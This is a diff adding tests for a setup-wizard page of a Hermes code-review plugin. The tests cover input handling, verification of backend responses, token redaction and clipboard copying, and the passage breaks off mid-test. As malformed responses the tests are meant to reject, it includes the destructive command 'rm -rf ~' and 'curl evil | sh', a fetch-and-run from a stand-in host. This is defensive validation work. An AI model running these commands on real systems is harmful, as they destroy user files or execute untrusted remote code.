@@ -30,6 +30,24 @@ function overview(...loops) {
   return { loops, read_at: 1800000000 }
 }
 
+// GET /setup as desktop_setup.setup_view gives it for a host with no loop (#2967): the
+// step list's own keys, the first rung next.
+function setupFixture({ next = 'try', loops = [], kept = {}, profiles = {}, withheld = false } = {}) {
+  const ask = (key, question, extra = {}) => ({ key, flag: '--' + key.replace(/_/g, '-'), question,
+    why: 'why ' + key, secret: false, optional: false, listed: false, ...extra })
+  const states = next === 'try' ? ['check', 'next', 'later', 'later', 'other']
+    : ['check', 'done', 'done', next === 'fix' ? 'next' : loops.some(l => !l.fixer) ? 'blocked' : 'done', 'other']
+  const steps = [['preflight', 'Check this host', []],
+    ['try', 'See one review', [ask('token', 'GitHub token that can read it', { secret: true }),
+      ask('repo', 'Repository, or the address of a pull request'), ask('pr', 'Pull request', { listed: true }),
+      ask('reviewer_profile', 'Hermes profile the reviewer runs as', { optional: true })]],
+    ['review', 'Install a loop that reviews', [ask('reviewer_token', 'Reviewer token', { secret: true })]],
+    ['fix', 'Add a fixer', [ask('fixer_token', 'Fixer token', { secret: true }), ask('fixer_profile', 'Fixer profile')]],
+    ['loop', 'Install a loop', []]]
+  return { next, loops, kept, withheld, profiles, steps: steps.map(([key, title, asks], i) =>
+    ({ key, title, needs: key === 'loop' ? '' : 'something for ' + key, result: '', verb: 'start', asks, state: states[i] })) }
+}
+
 async function harness({ cachedAge = null, queryClient: realQueryClient = null, HealthObserver = null } = {}) {
   const registrations = []
   const queries = {}
@@ -103,6 +121,7 @@ async function harness({ cachedAge = null, queryClient: realQueryClient = null, 
   queries.stats = good({ turns: {} })
   queries.health = good({ checks: [], counts: {}, offline: true })
   queries.settings = good(structuredClone(settingsFixture))
+  queries.setup = good(setupFixture())
   queries.records = good(recordsFixture())
   queries.deps = good(depsFixture())
   if (cachedAge !== null) cacheRows.push({ queryKey: ['diaktoros', 'now', 'seeded'],
@@ -162,7 +181,11 @@ async function harness({ cachedAge = null, queryClient: realQueryClient = null, 
       }]
     }
   }
-  const context = vm.createContext({ console, Date: FakeDate, performance: { now: () => elapsed }, Promise, Error, setTimeout, clearTimeout })
+  // The page's one use of a browser global: the clipboard its copy buttons write to (#2967).
+  const copies = []
+  let clipboard = { writeText: text => { copies.push(text); return Promise.resolve() } }
+  const context = vm.createContext({ console, Date: FakeDate, performance: { now: () => elapsed }, Promise, Error, setTimeout, clearTimeout,
+    navigator: { get clipboard() { return clipboard } } })
   const module = new vm.SourceTextModule(source, { context })
   await module.link(specifier => {
     const values = specifier === '@hermes/plugin-sdk' ? sdk : specifier === 'react' ? react : { jsx: element, jsxs: element }
@@ -177,6 +200,7 @@ async function harness({ cachedAge = null, queryClient: realQueryClient = null, 
   let actionResult = () => Promise.reject(new Error('fixture action not configured'))
   const hookCalls = []
   let hookResult = () => Promise.reject(new Error('fixture hook result not configured'))
+  const setupCalls = []
   const retryCalls = []
   let retryResult = { ok: false, error: new Error('fixture retry not configured') }
   const sockets = []
@@ -189,6 +213,7 @@ async function harness({ cachedAge = null, queryClient: realQueryClient = null, 
     rest: (path, opts) => {
       if (path === '/actions' && opts?.method === 'POST') { actionCalls.push(opts); return actionResult() }
       if (path === '/hooks' && opts?.method === 'POST') { hookCalls.push(opts); return hookResult() }
+      if (path === '/setup/command') setupCalls.push(opts)
       if (path === '/retry') {
         retryCalls.push(opts || {})
         return retryResult.ok ? Promise.resolve(retryResult.data) : Promise.reject(retryResult.error)
@@ -240,7 +265,7 @@ async function harness({ cachedAge = null, queryClient: realQueryClient = null, 
     queryFor: (key, query) => { scopedKinds.add(key[1]); keyedQueries.set(JSON.stringify(key), query) },
     actionCalls, actionResult: fn => { actionResult = fn },
     hookCalls, hookResult: fn => { hookResult = fn },
-    retryCalls, retryAnswer: data => { retryResult = { ok: true, data } },
+    setupCalls, copies, clipboard: value => { clipboard = value }, retryCalls, retryAnswer: data => { retryResult = { ok: true, data } },
     retryFails: error => { retryResult = { ok: false, error } },
     render, text, buttons, flatten, respond: value => { response = value; readError = null },
     readFails: (path, error = new Error('private transport fixture')) => { readErrorPath = path; readError = error },
@@ -3876,3 +3901,486 @@ if (process.env.DIAKTOROS_QUERY_CORE) {
     })
   }
 }
+
+
+// --- Set up: the first-run wizard's guide (#2967) -----------------------------------------------
+
+const setupSettle = async () => { for (let i = 0; i < 6; i++) await Promise.resolve() }
+const setupInputs = h => h.flatten(h.tree()).filter(n => n.type === 'Input' &&
+  ['Repository, or the address of a pull request', 'Pull request', 'Hermes profile the reviewer runs as',
+    'Fixer profile'].includes(n.props['aria-label']))
+const setupButton = (h, label) => h.buttons(h.tree()).find(b => b.props.children === label)
+const setupCode = h => h.flatten(h.tree()).filter(n => n.type === 'code').map(n => n.children.join(''))
+const setupCopy = (h, command) => h.flatten(h.tree()).filter(n => n.type === 'div' && n.children.some(c => c.type === 'code' &&
+  c.children.join('') === command)).at(-1).children.find(c => c.type === 'Button')
+
+test('setup: the steps are the host\'s, a token is never an input, and kept answers start the boxes', async () => {
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'acme/widgets', pr: '7' } }))
+  const text = h.text(h.render('page'))
+  assert.match(text, /Check this host Check any time .*See one review Next .*Install a loop that reviews Later .*Add a fixer Later .*Install a loop The other way in/)
+  assert.match(text, /This page takes no GitHub token and runs no step/)
+  assert.deepEqual(setupInputs(h).map(n => [n.props['aria-label'], n.props.value]),
+    [['Repository, or the address of a pull request', 'acme/widgets'], ['Pull request', '7'],
+      ['Hermes profile the reviewer runs as', '']])
+  assert.match(text, /GitHub token that can read it: asked in the terminal, never here\./)
+  assert.equal(h.flatten(h.tree()).filter(n => n.type === 'Input' && /token/i.test(n.props['aria-label'] || '')).length, 0)
+  assert.match(text, /Hermes profile the reviewer runs as · optional/)
+  // Nothing was asked of the host for rendering: no host check and no command without a click.
+  assert.deepEqual(h.calls.filter(c => typeof c === 'string' && c.includes('/setup')), [])
+  assert.equal(h.setupCalls.length, 0)
+})
+
+test('setup: the command is the host\'s answer to exactly the typed answers, and a problem shows no command', async () => {
+  const h = await harness()
+  h.render('page')
+  const type = (label, value) => setupInputs(h).find(n => n.props['aria-label'] === label).props.onChange({ target: { value } })
+  type('Repository, or the address of a pull request', '  https://github.com/acme/widgets/pull/7  ')
+  type('Hermes profile the reviewer runs as', '   ')
+  const terminal = [{ question: 'GitHub token that can read it', why: 'w' }]
+  h.respond({ step: 'try', problems: {}, profiles: {}, command: 'hermes dk start --repo=acme/widgets --pr=7', terminal })
+  setupButton(h, 'Show the command').props.onClick()
+  assert.equal(setupButton(h, 'Checking…').props.disabled, true)
+  await setupSettle()
+  // Blank boxes are left out, typed ones are trimmed, and nothing else is sent.
+  assert.equal(JSON.stringify(h.setupCalls), JSON.stringify([{ method: 'POST', body: { step: 'try',
+    answers: { repo: 'https://github.com/acme/widgets/pull/7' } } }]))
+  assert.deepEqual(setupCode(h), ['hermes dk start --repo=acme/widgets --pr=7'])
+  assert.match(h.text(h.tree()), /Run this in a terminal\. It asks for anything left out, and for: GitHub token that can read it\./)
+  // Typing again takes the shown command away: it no longer answers what is in the boxes.
+  type('Pull request', 'seven')
+  assert.deepEqual(setupCode(h), [])
+  h.respond({ step: 'try', problems: { pr: 'a pull request is its number' }, profiles: {}, command: '', terminal })
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.match(h.text(h.tree()), /a pull request is its number/)
+  assert.deepEqual(setupCode(h), [])
+  assert.equal(JSON.stringify(h.setupCalls[1].body.answers),
+    JSON.stringify({ repo: 'https://github.com/acme/widgets/pull/7', pr: 'seven' }))
+})
+
+test('setup: an answer that cannot be verified, or a failed request, shows no command', async () => {
+  const good = { step: 'try', problems: {}, profiles: {}, command: 'hermes dk start --repo=a/b', terminal: [] }
+  const bad = [{ ...good, problems: { repo: 'wrong' } }, { ...good, command: 'rm -rf ~' }, { ...good, command: '' },
+    { ...good, step: 'fix' }, { ...good, problems: { token: 'x' }, command: '' }, { ...good, terminal: [{}] },
+    { ...good, problems: { repo: '' }, command: '' }, null, [], { ...good, profiles: undefined },
+    { ...good, profiles: { reviewer_profile: { name: 'r', valid: true, exists: false, commands: ['rm -rf ~'] } } },
+    { ...good, profiles: { reviewer_profile: { name: 'r', valid: true, exists: false, commands: [] } } },
+    { ...good, profiles: { reviewer_profile: { name: 'r', valid: true, exists: true, commands: ['hermes -p r model'] } } },
+    { ...good, profiles: { reviewer_profile: { name: 'R!', valid: false, exists: true, commands: [] } } },
+    { ...good, profiles: { token: { name: 'r', valid: true, exists: true, commands: [] } } }]
+  for (const answer of bad) {
+    const h = await harness()
+    h.render('page')
+    h.respond(answer)
+    setupButton(h, 'Show the command').props.onClick()
+    await setupSettle()
+    assert.match(h.text(h.tree()), /Command not built\. Backend response could not be verified\./, JSON.stringify(answer))
+    assert.deepEqual(setupCode(h), [])
+  }
+  // Defense in depth: a token the host let through in a command is not shown.
+  const leaky = await harness()
+  leaky.render('page')
+  leaky.respond({ ...good, command: 'hermes dk start --reviewer-profile=ghp_THESECRETVALUE0123456789' })
+  setupButton(leaky, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.deepEqual(setupCode(leaky), ['hermes dk start --reviewer-profile=[redacted]'])
+  const h = await harness()
+  h.render('page')
+  h.readFails('/setup/command', new Error('400: {"detail":"ghp_THESECRETVALUE0123456789 /home/private"}'))
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.match(h.text(h.tree()), /Command not built\. Backend read failed\./)
+  assert.doesNotMatch(h.text(h.tree()), /THESECRET|\/home\/private/)
+})
+
+test('setup: the host check is read on a click, with each missing thing and its fix', async () => {
+  const h = await harness()
+  h.render('page')
+  h.respond({ ready: true, missing: [], runtimes: ['needed: Rust at /r', '– Go: none ghp_THESECRETVALUE0123456789'] })
+  setupButton(h, 'Check this host').props.onClick()
+  assert.equal(setupButton(h, 'Checking…').props.disabled, true)
+  await setupSettle()
+  assert.deepEqual(h.calls.filter(c => c === '/setup/preflight'), ['/setup/preflight'])
+  let text = h.text(h.tree())
+  assert.match(text, /This host can run a sandboxed turn\. needed: Rust at \/r – Go: none \[redacted\]/)
+  assert.doesNotMatch(text, /THESECRET/)
+  h.respond({ ready: false, runtimes: [], missing: [{ name: 'bwrap', detail: 'not on PATH', fix: 'apt install bubblewrap' }] })
+  setupButton(h, 'Check this host').props.onClick()
+  await setupSettle()
+  text = h.text(h.tree())
+  assert.match(text, /cannot run a sandboxed turn yet\. Missing: bwrap: not on PATH Fix: apt install bubblewrap/)
+  assert.doesNotMatch(text, /This host can run a sandboxed turn\./)
+  for (const answer of [{ ready: true, runtimes: [], missing: [{ name: 'x', detail: '', fix: '' }] },
+    { ready: false, runtimes: [], missing: [] }, { ready: true, missing: [] }, { ready: 'yes', runtimes: [], missing: [] }]) {
+    h.respond(answer)
+    setupButton(h, 'Check this host').props.onClick()
+    await setupSettle()
+    assert.match(h.text(h.tree()), /Host check not read\. Backend response could not be verified\./, JSON.stringify(answer))
+    assert.doesNotMatch(h.text(h.tree()), /can run a sandboxed turn\.|Missing:/)
+  }
+  setupButton(h, 'Check again').props.onClick()
+  assert.equal(h.calls.at(-1), 'refetch')
+})
+
+test('setup: a loop that only reviews carries the command that reaches it, and no boxes once a loop is here', async () => {
+  const h = await harness()
+  const loops = [{ id: 'w', repo: 'acme/widgets', fixer: false, fixer_way: 'start', fixer_command: 'hermes dk start --repo=acme/widgets' },
+    { id: 'h', repo: 'acme/hooked', fixer: false, fixer_way: 'sweep', fixer_command: 'hermes dk set --loop=h --ingress=sweep' },
+    { id: 'd', repo: 'acme/double', fixer: false, fixer_way: 'setup', fixer_command: 'hermes dk setup --add-fixer --id=d' },
+    { id: 'g', repo: 'acme/gadgets', fixer: true, fixer_way: '', fixer_command: '' }]
+  h.queries.setup = h.good(setupFixture({ next: 'fix', loops }))
+  const text = h.text(h.render('page'))
+  assert.match(text, /See one review Done .*Install a loop that reviews Done .*Add a fixer Next/)
+  assert.deepEqual(setupCode(h), ['hermes dk start --repo=acme/widgets', 'hermes dk set --loop=h --ingress=sweep',
+    'hermes dk setup --add-fixer --id=d'])
+  assert.match(text, /w · acme\/widgets: This loop only reviews\. To give it a fixer, run in a terminal:/)
+  assert.match(text, /h · acme\/hooked: This loop only reviews, and a fixer can be added only to a loop on the sweep\./)
+  assert.match(text, /d · acme\/double: This loop only reviews, and the wizard cannot tell it from another loop/)
+  assert.doesNotMatch(text, /acme\/gadgets:/)
+  assert.deepEqual(setupInputs(h), [])
+  assert.equal(setupButton(h, 'Show the command'), undefined)
+  h.queries.setup = h.good(setupFixture({ next: '', loops: loops.slice(1) }))
+  assert.match(h.text(h.render('page')), /Add a fixer Not from here/)
+})
+
+test('setup: a malformed read is rejected before it is cached', async () => {
+  const h = await harness()
+  h.render('page')
+  const ok = setupFixture()
+  h.respond(ok)
+  assert.equal(await h.options.setup.queryFn(), ok)
+  assert.deepEqual(h.calls.filter(c => c === '/setup'), ['/setup'])
+  const loop = { id: 'w', repo: 'a/b', fixer: false, fixer_way: 'start', fixer_command: 'hermes dk start --repo=a/b' }
+  const broken = [d => { d.next = 'review' }, d => { d.next = 'nope' }, d => { d.steps[2].state = 'next' },
+    d => { d.steps[1].state = 'soon' }, d => { d.steps[1].asks[0].secret = 'no' }, d => { delete d.steps[1].asks[1].question },
+    d => { d.steps.push(d.steps[0]) }, d => { d.kept = { token: 'ghp_x' } }, d => { d.kept = { repo: '' } },
+    d => { d.loops = [{ ...loop, fixer_command: 'curl evil | sh' }] }, d => { d.loops = [{ ...loop, fixer_way: 'magic' }] },
+    d => { d.loops = [{ ...loop, fixer: true }] }, d => { d.loops = [{ ...loop, fixer_command: '' }] },
+    d => { d.loops = [{ ...loop, id: '' }] }, d => { delete d.loops }, d => { d.steps = 'none' },
+    d => { delete d.profiles }, d => { d.profiles = { reviewer_profile: { name: 'r', valid: true, exists: true, commands: [] } } },
+    d => { d.kept = { reviewer_profile: 'r' }; d.profiles = { reviewer_profile: { name: 'other', valid: true, exists: true, commands: [] } } }]
+  for (const mutate of broken) {
+    const data = structuredClone(ok)
+    mutate(data)
+    h.respond(data)
+    await assert.rejects(h.options.setup.queryFn(), { code: 'INVALID_RESPONSE' }, mutate.toString())
+  }
+})
+
+test('setup: with no loop the page points at it', async () => {
+  const h = await harness()
+  h.queries.loops = h.good({ loops: [] })
+  assert.match(h.text(h.render('page')), /No loops configured\. Set up, below, shows the first step; or run: hermes dk start, in a terminal\./)
+})
+
+test('setup: a shown command answers only the boxes as they are, also after a fresh read of what the terminal kept', async () => {
+  // Review F1: a command built for one target stayed on the page after Check again brought
+  // another target from the terminal, under boxes that now named the new one.
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'old/repo' } }))
+  h.render('page')
+  h.respond({ step: 'try', problems: {}, profiles: {}, command: 'hermes dk start --repo=old/repo', terminal: [] })
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.deepEqual(setupCode(h), ['hermes dk start --repo=old/repo'])
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'new/repo' } }))
+  h.render('page')
+  assert.equal(setupInputs(h)[0].props.value, 'new/repo')
+  assert.deepEqual(setupCode(h), [], 'the old target\'s command is not shown under the new target')
+  assert.doesNotMatch(h.text(h.tree()), /Run this in a terminal/)
+  // The same answers again are the answers it was built for: it is shown again, unchanged.
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'old/repo' } }))
+  h.render('page')
+  assert.deepEqual(setupCode(h), ['hermes dk start --repo=old/repo'])
+  // A problem and a failure are bound the same way.
+  h.respond({ step: 'try', problems: { repo: 'not a repository' }, profiles: {}, command: '', terminal: [] })
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.match(h.text(h.tree()), /not a repository/)
+  setupInputs(h)[0].props.onChange({ target: { value: 'other/repo' } })
+  assert.doesNotMatch(h.text(h.tree()), /not a repository/)
+  // An answer that arrives after the boxes changed is not shown either.
+  h.respond({ step: 'try', problems: {}, profiles: {}, command: 'hermes dk start --repo=other/repo', terminal: [] })
+  setupButton(h, 'Show the command').props.onClick()
+  setupInputs(h)[0].props.onChange({ target: { value: 'late/repo' } })
+  await setupSettle()
+  assert.deepEqual(setupCode(h), [])
+})
+
+test('setup: each command has a button that copies exactly what is shown, and says whether it did', async () => {
+  // Review F2.
+  const h = await harness()
+  const loops = [{ id: 'w', repo: 'acme/widgets', fixer: false, fixer_way: 'start', fixer_command: 'hermes dk start --repo=acme/widgets' },
+    { id: 'd', repo: 'acme/double', fixer: false, fixer_way: 'setup', fixer_command: 'hermes dk setup --add-fixer --id=d' }]
+  h.queries.setup = h.good(setupFixture({ next: 'fix', loops }))
+  h.render('page')
+  assert.doesNotMatch(h.text(h.tree()), /Copied\.|Not copied/)
+  setupCopy(h, 'hermes dk setup --add-fixer --id=d').props.onClick()
+  await setupSettle()
+  assert.deepEqual(h.copies, ['hermes dk setup --add-fixer --id=d'])
+  // Said once, beside the command that was copied and not the other one.
+  const said = h.flatten(h.tree()).filter(n => n.type === 'span' && n.props.role === 'status')
+  assert.deepEqual(said.map(n => n.children.join('')), ['Copied.'])
+  assert.equal(h.flatten(h.tree()).find(n => n.type === 'div' && n.children.includes(said[0])).children[0].children.join(''),
+    'hermes dk setup --add-fixer --id=d')
+  // A clipboard that refuses, throws, or is not there says so, with what to do instead.
+  for (const broken of [{ writeText: () => Promise.reject(new Error('denied')) }, { writeText: () => { throw new Error('no') } },
+    {}, undefined]) {
+    h.clipboard(broken)
+    setupCopy(h, 'hermes dk start --repo=acme/widgets').props.onClick()
+    await setupSettle()
+    assert.deepEqual(h.flatten(h.tree()).filter(n => n.type === 'span' && n.props.role === 'status').map(n => n.children.join('')),
+      ['Not copied: select the command and copy it.'])
+    setupCopy(h, 'hermes dk setup --add-fixer --id=d').props.onClick()
+    await setupSettle()
+  }
+  assert.equal(h.copies.length, 1)
+  // What is copied is what is shown: a token the host let through is not put on the clipboard.
+  const leaky = await harness()
+  leaky.render('page')
+  leaky.respond({ step: 'try', problems: {}, profiles: {}, terminal: [], command: 'hermes dk start --reviewer-profile=ghp_THESECRETVALUE0123456789' })
+  setupButton(leaky, 'Show the command').props.onClick()
+  await setupSettle()
+  setupCopy(leaky, 'hermes dk start --reviewer-profile=[redacted]').props.onClick()
+  await setupSettle()
+  assert.deepEqual(leaky.copies, ['hermes dk start --reviewer-profile=[redacted]'])
+})
+
+test('setup: a profile Hermes lacks is named with Hermes\'s commands, one it has is said, and a re-check updates it', async () => {
+  // Review F3.
+  const missing = { name: 'nonexistent', valid: true, exists: false,
+    commands: ['hermes -p default profile create nonexistent', 'hermes -p nonexistent model'] }
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'acme/widgets', reviewer_profile: 'nonexistent' }, profiles: { reviewer_profile: missing } }))
+  let text = h.text(h.render('page'))
+  assert.match(text, /Hermes has no profile named nonexistent yet\. The terminal offers to make it; or run these, then Check again:/)
+  assert.deepEqual(setupCode(h), missing.commands)
+  // Check again, after the profile was made in a terminal: the host now says it is there.
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'acme/widgets', reviewer_profile: 'nonexistent' },
+    profiles: { reviewer_profile: { ...missing, exists: true, commands: [] } } }))
+  text = h.text(h.render('page'))
+  assert.match(text, /Hermes has a profile named nonexistent\./)
+  assert.doesNotMatch(text, /no profile named/)
+  assert.deepEqual(setupCode(h), [])
+  // A typed name says nothing until the host is asked about it, then the host's answer shows.
+  setupInputs(h)[2].props.onChange({ target: { value: 'fresh' } })
+  assert.doesNotMatch(h.text(h.tree()), /profile named/)
+  h.respond({ step: 'try', problems: {}, terminal: [], command: 'hermes dk start --repo=acme/widgets --reviewer-profile=fresh',
+    profiles: { reviewer_profile: { name: 'fresh', valid: true, exists: false, commands: ['hermes -p default profile create fresh', 'hermes -p fresh model'] } } })
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.match(h.text(h.tree()), /Hermes has no profile named fresh yet\./)
+  assert.deepEqual(setupCode(h), ['hermes -p default profile create fresh', 'hermes -p fresh model',
+    'hermes dk start --repo=acme/widgets --reviewer-profile=fresh'])
+  h.respond({ step: 'try', problems: {}, terminal: [], command: 'hermes dk start --repo=acme/widgets --reviewer-profile=Bad\\ Name',
+    profiles: { reviewer_profile: { name: 'Bad Name', valid: false, exists: false, commands: [] } } })
+  setupInputs(h)[2].props.onChange({ target: { value: 'Bad Name' } })
+  assert.doesNotMatch(h.text(h.tree()), /profile named fresh/, 'the answer about another name is gone with it')
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.match(h.text(h.tree()), /Hermes has no profile named Bad Name and cannot make one with that name: a new profile’s name is lowercase letters, digits, - and _/)
+})
+
+test('setup: Check again asks the host again about the boxes, so a profile made since then is seen', async () => {
+  // Review of #3373, F3 again: after a command was built for a missing profile, the older
+  // answer hid the fresh read, and a typed name was never re-asked at all.
+  const commands = ['hermes -p default profile create rev', 'hermes -p rev model']
+  const missing = { name: 'rev', valid: true, exists: false, commands }
+  const present = { name: 'rev', valid: true, exists: true, commands: [] }
+  const answer = profile => ({ step: 'try', problems: {}, terminal: [], profiles: { reviewer_profile: profile },
+    command: 'hermes dk start --repo=acme/widgets --reviewer-profile=rev' })
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'acme/widgets', reviewer_profile: 'rev' }, profiles: { reviewer_profile: missing } }))
+  h.render('page')
+  h.respond(answer(missing))
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.deepEqual(setupCode(h), [...commands, 'hermes dk start --repo=acme/widgets --reviewer-profile=rev'])
+  // The profile is made in a terminal; then Check again.
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'acme/widgets', reviewer_profile: 'rev' }, profiles: { reviewer_profile: present } }))
+  h.respond(answer(present))
+  setupButton(h, 'Check again').props.onClick()
+  assert.ok(h.calls.includes('refetch'))
+  await setupSettle()
+  assert.equal(h.setupCalls.length, 2, 'the boxes were asked about again')
+  let text = h.text(h.tree())
+  assert.match(text, /Hermes has a profile named rev\./)
+  assert.doesNotMatch(text, /no profile named rev/)
+  assert.deepEqual(setupCode(h), ['hermes dk start --repo=acme/widgets --reviewer-profile=rev'])
+  // A name only typed, with no command asked for yet: Check again asks about it too.
+  const typed = await harness()
+  typed.render('page')
+  setupInputs(typed)[2].props.onChange({ target: { value: 'rev' } })
+  assert.doesNotMatch(typed.text(typed.tree()), /profile named/)
+  typed.respond(answer(missing))
+  setupButton(typed, 'Check again').props.onClick()
+  await setupSettle()
+  assert.equal(JSON.stringify(typed.setupCalls[0].body), JSON.stringify({ step: 'try', answers: { reviewer_profile: 'rev' } }))
+  assert.match(typed.text(typed.tree()), /Hermes has no profile named rev yet\./)
+  typed.respond(answer(present))
+  setupButton(typed, 'Check again').props.onClick()
+  await setupSettle()
+  assert.match(typed.text(typed.tree()), /Hermes has a profile named rev\./)
+  assert.doesNotMatch(typed.text(typed.tree()), /no profile named rev/)
+  // With nothing showing and no profile named, Check again asks the host nothing about the boxes.
+  const plain = await harness()
+  plain.render('page')
+  setupButton(plain, 'Check again').props.onClick()
+  await setupSettle()
+  assert.equal(plain.setupCalls.length, 0)
+  // A command that is showing is asked for again, profile or not.
+  setupInputs(plain)[0].props.onChange({ target: { value: 'acme/widgets' } })
+  plain.respond({ step: 'try', problems: {}, terminal: [], profiles: {}, command: 'hermes dk start --repo=acme/widgets' })
+  setupButton(plain, 'Show the command').props.onClick()
+  await setupSettle()
+  setupButton(plain, 'Check again').props.onClick()
+  await setupSettle()
+  assert.equal(plain.setupCalls.length, 2)
+  assert.deepEqual(setupCode(plain), ['hermes dk start --repo=acme/widgets'])
+  // And a re-ask that fails says so, with the old answer gone.
+  h.readFails('/setup/command', new Error('503'))
+  setupButton(h, 'Check again').props.onClick()
+  await setupSettle()
+  text = h.text(h.tree())
+  assert.match(text, /Command not built\. Backend read failed\./)
+  assert.deepEqual(setupCode(h), [])
+})
+
+test('setup: a profile box takes a name as long as the host does, and sends it whole', async () => {
+  // Review of #3373, F4, second round: every box stopped at 200 characters, and the host cut a
+  // longer kept name to 200, which names another profile.
+  const long = 'A.'.repeat(105) + 'A'
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'acme/widgets', reviewer_profile: long },
+    profiles: { reviewer_profile: { name: long, valid: true, exists: true, commands: [] } } }))
+  assert.match(h.text(h.render('page')), new RegExp('Hermes has a profile named ' + long.replaceAll('.', '\\.') + '\\.'))
+  const lengths = Object.fromEntries(setupInputs(h).map(input => [input.props['aria-label'], input.props.maxLength]))
+  assert.equal(lengths['Hermes profile the reviewer runs as'], 255)
+  assert.equal(lengths['Repository, or the address of a pull request'], 200)
+  assert.equal(lengths['Pull request'], 200)
+  assert.equal(setupInputs(h).find(input => input.props.value === long).props.value.length, 211)
+  h.respond({ step: 'try', problems: {}, command: 'hermes dk start --repo=acme/widgets --reviewer-profile=' + long,
+    terminal: [], profiles: { reviewer_profile: { name: long, valid: true, exists: true, commands: [] } } })
+  setupButton(h, 'Check again').props.onClick()
+  await setupSettle()
+  assert.equal(h.setupCalls[0].body.answers.reviewer_profile, long)
+})
+
+test('setup: answers the terminal kept and the page withholds are said to be, and none is filled in', async () => {
+  // Review of #3373, F7: a kept reviewer profile was left out in silence while the repository
+  // and pull request kept with it filled the boxes, and built a command that reviewed as someone else.
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ withheld: true }))
+  const text = h.text(h.render('page'))
+  assert.match(text, /The terminal kept answers from a run that stopped, and they are not shown here/)
+  assert.match(text, /Run hermes dk start with no flags in a terminal; it offers what it kept\./)
+  assert.deepEqual(setupInputs(h).map(input => input.props.value), ['', '', ''])
+  assert.deepEqual(setupCode(h), [])
+  // Not said when nothing is withheld, and a reply that withholds and shows at once is refused.
+  h.queries.setup = h.good(setupFixture({ kept: { repo: 'acme/widgets' } }))
+  assert.doesNotMatch(h.text(h.render('page')), /not shown here/)
+  for (const bad of [setupFixture({ withheld: true, kept: { repo: 'acme/widgets' } }), { ...setupFixture(), withheld: undefined }]) {
+    h.respond(bad)
+    await assert.rejects(h.options.setup.queryFn(), /setup/)
+  }
+  h.respond(setupFixture({ withheld: true }))
+  assert.equal((await h.options.setup.queryFn()).withheld, true)
+})
+
+test('setup: an answer that comes back after a later question was asked does not replace the later answer', async () => {
+  // Review of #3373, F3, fourth round: Check again is held only while the read of the steps is
+  // out, so a second check can start while the first one's question about the boxes is. The
+  // first reply, arriving last, put its older status and create commands back on the page.
+  const commands = ['hermes -p default profile create rev', 'hermes -p rev model']
+  const reply = profile => ({ step: 'try', problems: {}, command: 'hermes dk start --repo=acme/widgets --reviewer-profile=rev',
+    terminal: [], profiles: { reviewer_profile: profile } })
+  const missing = { name: 'rev', valid: true, exists: false, commands }
+  const present = { name: 'rev', valid: true, exists: true, commands: [] }
+  for (const first of ['answers', 'fails']) {
+    const h = await harness()
+    h.queries.setup = h.good(setupFixture({ kept: { repo: 'acme/widgets', reviewer_profile: 'rev' }, profiles: { reviewer_profile: missing } }))
+    h.render('page')
+    let release
+    h.respond(new Promise((resolve, reject) => { release = first === 'answers' ? () => resolve(reply(missing)) : () => reject(new Error('503')) }))
+    setupButton(h, 'Check again').props.onClick()
+    // The profile is made in a terminal, and the second check sees it.
+    h.respond(reply(present))
+    setupButton(h, 'Check again').props.onClick()
+    await setupSettle()
+    assert.equal(h.setupCalls.length, 2)
+    assert.match(h.text(h.tree()), /Hermes has a profile named rev\./)
+    // The first reply arrives now, and changes nothing.
+    release()
+    await setupSettle()
+    const text = h.text(h.tree())
+    assert.match(text, /Hermes has a profile named rev\./, first)
+    assert.doesNotMatch(text, /no profile named rev|Command not built|was not checked/, first)
+    assert.deepEqual(setupCode(h), ['hermes dk start --repo=acme/widgets --reviewer-profile=rev'], first)
+  }
+})
+
+test('setup: a profile\'s status is never said from an answer older than the question in flight, or after it failed', async () => {
+  // Review of #3373, F3, third round: while the re-check was out, and after it failed, the page
+  // fell back to the older read and went on saying the profile was missing, with its commands.
+  const commands = ['hermes -p default profile create rev', 'hermes -p rev model']
+  const missing = { name: 'rev', valid: true, exists: false, commands }
+  const kept = () => setupFixture({ kept: { repo: 'acme/widgets', reviewer_profile: 'rev' }, profiles: { reviewer_profile: missing } })
+  const stale = /no profile named rev|Hermes has a profile named rev/
+  const h = await harness()
+  h.queries.setup = h.good(kept())
+  assert.match(h.text(h.render('page')), /Hermes has no profile named rev yet\./)
+  // Check again, and the host's answer about the boxes has not come back yet.
+  let settle
+  h.respond(new Promise(resolve => { settle = resolve }))
+  setupButton(h, 'Check again').props.onClick()
+  let text = h.text(h.tree())
+  assert.match(text, /Checking whether Hermes has this profile…/)
+  assert.doesNotMatch(text, stale)
+  assert.deepEqual(setupCode(h), [], 'the create commands are not offered while the check is out')
+  // It fails: said, and still nothing from the older read.
+  h.readFails('/setup/command', new Error('503'))
+  settle(Promise.reject(new Error('503')))
+  await setupSettle()
+  text = h.text(h.tree())
+  assert.match(text, /Whether Hermes has this profile was not checked\. Check again\./)
+  assert.match(text, /Command not built\. Backend read failed\./)
+  assert.doesNotMatch(text, stale)
+  assert.deepEqual(setupCode(h), [])
+  // The read of what the terminal kept speaks only when it is neither in flight nor failed.
+  for (const [change, said] of [[{ isFetching: true }, /Checking whether Hermes has this profile…/],
+    [{ isError: true, error: new Error('offline') }, /Whether Hermes has this profile was not checked\./],
+    [{ isError: true, error: new Error('offline'), isFetching: true }, /Checking whether Hermes has this profile…/]]) {
+    const read = await harness()
+    read.queries.setup = { ...read.good(kept()), ...change }
+    text = read.text(read.render('page'))
